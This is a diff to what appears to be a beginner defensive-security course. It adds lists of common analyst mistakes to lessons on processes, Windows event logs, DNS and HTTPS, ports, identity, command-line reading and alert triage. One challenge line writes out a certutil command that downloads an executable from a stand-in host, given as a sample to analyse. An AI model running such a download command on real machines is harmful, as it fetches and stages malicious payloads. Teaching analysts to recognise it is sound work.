@@ -66,6 +66,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Open Task Manager (Windows) or `ps aux` (Linux) on a lab machine, pick three running processes, and write down Name, PID, Parent, Owner, and Full Path.',
       challenge: 'You see `lsass.exe` running from `C:\\ProgramData\\lsass.exe` at 02:30 UTC. Name two immediate checks and state why you must not reboot first.',
     },
+    mistakes: [
+      "Rebooting a suspicious host first — restarting wipes live RAM evidence (injected code, decrypted strings, open sockets) that disk scans never see.",
+      "Trusting a process name alone without checking its full path, parent process, and signer (`scvhost.exe` in Temp is not `svchost.exe` in System32).",
+      "Assuming a background service only runs when a user clicks something — attackers favor services because they survive reboots silently.",
+    ],
     takeaway: 'A computer is a CPU executing instructions, RAM holding the live working copy, storage remembering everything, and processes — including invisible background services — doing the work. Every security story you will ever read is a story about one of those parts being misused. When telemetry says "process 4172 did something", you now know what a process is, why its parent matters, and why the file on disk is only half the story.',
   },
   // ----------------------------------------------------------
@@ -120,6 +125,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Compare Windows System Event 7045 vs Security Event 4697 and list the exact directory where legitimate OS binaries normally reside.',
       challenge: 'A developer claims a new scheduled task pointing to `C:\\Users\\Public\\sync.ps1` is benign. List three pieces of evidence that would confirm or refute that claim.',
     },
+    mistakes: [
+      "Confusing Windows Event 7045 (System log) with Security Event 4697 (Security log) — or blaming Sysmon for Event IDs it never emits.",
+      "Ignoring who owns a scheduled task or service; SYSTEM-level persistence created by a standard user account is a high-signal anomaly.",
+      "Treating every strange file path under AppData or Temp as malware without checking patch/change tickets and binary signatures.",
+    ],
     takeaway: 'The OS shares the hardware, manages files and permissions, tracks user identities with authority levels, and writes the logs you will live in. Files live in trees you can read; users sit on a privilege ladder whose top rung owns the machine; services and scheduled tasks keep work alive with nobody watching — which is exactly what an attacker wants too. Every Windows event you will ever read is the OS reporting on one of these mechanisms doing its job or being abused.',
   },
   // ----------------------------------------------------------
@@ -178,6 +188,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Trace the five steps of loading `https://example.org` (DNS → TCP/QUIC → TLS → HTTP GET → render) and note which log source sees each step.',
       challenge: 'If a workstation uses DNS-over-HTTPS (DoH), explain why a perimeter port-53 tap returns zero hits and which telemetry source replaces it.',
     },
+    mistakes: [
+      "Thinking a green HTTPS padlock means a website is trustworthy — phishing sites get valid TLS certificates in minutes; HTTPS only encrypts transit.",
+      "Skipping DNS logs because HTTP content is encrypted — DNS queries and TLS SNI still reveal where a host went and when.",
+      "Treating one unusual domain visit as C2 without checking query cadence, payload rhythm, and whether other hosts also resolved it.",
+    ],
     takeaway: 'The web is a five-step conversation — resolve the name, connect, request, respond, render — and every web-borne attack is an abuse of one of those steps. DNS translates names to addresses and leaves a diary behind; HTTPS encrypts content but not the existence of conversations; the padlock proves encryption, not honesty. Normal traffic has a human rhythm; malware traffic has machine rhythm. You will spend this course learning to hear the difference.',
   },
   // ----------------------------------------------------------
@@ -232,6 +247,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'From a sample netstat table, label each connection as client-initiated or server-listening using source vs destination port numbers.',
       challenge: 'Explain why a core router firewall log shows zero records of a file transfer between two workstations sharing the same VLAN.',
     },
+    mistakes: [
+      "Reading ephemeral source ports (49152–65535) as the service being accessed — identify the protocol from the server listening port instead.",
+      "Forgetting NAT when pivoting on a public IP — one office egress IP can hide hundreds of internal workstations until you check firewall/DHCP logs.",
+      "Confusing horizontal port scans (many hosts, one port) with vertical scans (one host, many ports) or steady C2 beaconing (one host, one target, fixed interval).",
+    ],
     takeaway: 'IP addresses name machines; ports name programs; protocols are the agreed languages between them. Switches wire the local network, routers bridge networks and rewrite addresses on the way. A connection table reads like a diary — protocol, local, remote, state — and its two most important shapes are scans (one source, many targets, mapping) and beacons (one source, one target, ticking). You now hold the vocabulary every later module builds evidence with.',
   },
   // ----------------------------------------------------------
@@ -282,6 +302,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Write down one concrete example where authentication succeeds but authorization correctly denies access (403 / Access Denied).',
       challenge: 'A colleague resets the password of a phished user and closes the ticket. Explain the exact security gap left open and how to close it.',
     },
+    mistakes: [
+      "Treating a successful sign-in (authentication) as proof the user is authorized or benign — stolen session tokens skip password and MFA prompts completely.",
+      "Disabling MFA alerts when a user reports \"probably just me\" without verifying the source IP, device state, and sign-in location.",
+      "Granting standing admin rights instead of least privilege/just-in-time access — broad permissions turn one phished account into a domain incident.",
+    ],
     takeaway: 'Authentication proves who; authorization decides what; accounting records what happened. Passwords establish identity, MFA hardens it, and the session token that follows is a key attackers would rather steal than earn. Least privilege caps blast radius, groups move authority, and a successful sign-in is a claim requiring corroboration — not a conclusion. These distinctions are the load-bearing walls of every identity investigation you will ever run.',
   },
   // ----------------------------------------------------------
@@ -336,6 +361,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Explain in plain English what `Get-Process`, `grep -i failed`, and `sort | uniq -c | sort -rn` do without modifying system state.',
       challenge: 'Read `certutil -urlcache -f http://x.example/stage.exe C:\\Users\\Public\\s.exe` aloud as a verb-object sentence and name the next two logs to inspect.',
     },
+    mistakes: [
+      "Running unfamiliar attacker commands directly on your workstation to \"see what they do\" — always inspect or decode safely in an isolated sandbox.",
+      "Closing PowerShell alerts with `-EncodedCommand` just because the base64 looks short — always decode the UTF-16LE payload before deciding.",
+      "Forgetting that `grep`, `Get-Process`, and `netstat` are read-only checks; verify flags carefully before copying destructive commands into a shell.",
+    ],
     takeaway: 'The command line scales: one typed line becomes fleet-wide automation — for defenders and attackers equally. Navigation, inspection and connection commands are your new native tongue; scripts make commands travel; encoded commands hide intent until decoded. Every line you will ever see in telemetry is a sentence you can learn to read. Practice in the lab, treat every command as consequential, and the terminal stops being intimidating and becomes the most honest instrument in the building.',
   },
   // ----------------------------------------------------------
@@ -386,6 +416,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Rewrite "The laptop got ransomware from an email" into separate Observed, Inferred, and Unknown lines.',
       challenge: 'Match patching, phishing-resistant MFA, and immutable tested backups to the exact attack class each control mitigates best.',
     },
+    mistakes: [
+      "Writing verdicts as facts before separating Observed evidence, Inferred conclusions, and Unknown gaps.",
+      "Calling every high-severity alert a confirmed breach — severity measures potential impact/queue priority, not proof of compromise.",
+      "Ignoring business context and change windows, which drives alert fatigue by escalating authorized IT maintenance as incidents.",
+    ],
     takeaway: 'Threats exploit vulnerabilities; controls intervene; risk is the conversation about how much of each to accept. The defender mindset — assume breach, verify claims, evidence before verdicts — is a set of habits you build now, not a title you earn later. And the calibration discipline (unusual is a question, not an answer) is what the entire rest of this course trains, module by module, artifact by artifact.',
   },
   // ----------------------------------------------------------
@@ -436,6 +471,11 @@ export const M0_LESSONS: TrackLesson[] = [
       guided: 'Take any single line from a SIEM table and map every field to When, Who, What, Outcome, and Where.',
       challenge: 'Explain why closing a false positive with just "FP — benign" hurts next week\'s SOC shift, and write a two-sentence tuning note instead.',
     },
+    mistakes: [
+      "Confusing a False Positive (detection misfired on harmless behavior) with a Benign True Positive (rule correctly fired on authorized activity like a scheduled scan).",
+      "Relying only on fragile IOCs (IPs/hashes) that attackers rotate in minutes instead of also writing durable behavioral detections for TTPs.",
+      "Raising an incident ticket from a single alert without answering When, Who, What, Outcome, and Where from corroborated logs.",
+    ],
     takeaway: 'Logs are the diary systems write about themselves, and investigations are the art of interrogating that diary. Events become alerts when detections claim relevance; alerts become your work when you classify them against evidence; true positives become incidents when they warrant response. IOCs are artifacts (fast, perishable), TTPs are behaviors (slow, durable), and the analyst is the judgment layer between pattern-matching and truth. Everything else in this course equips that judgment.',
   },
 ]
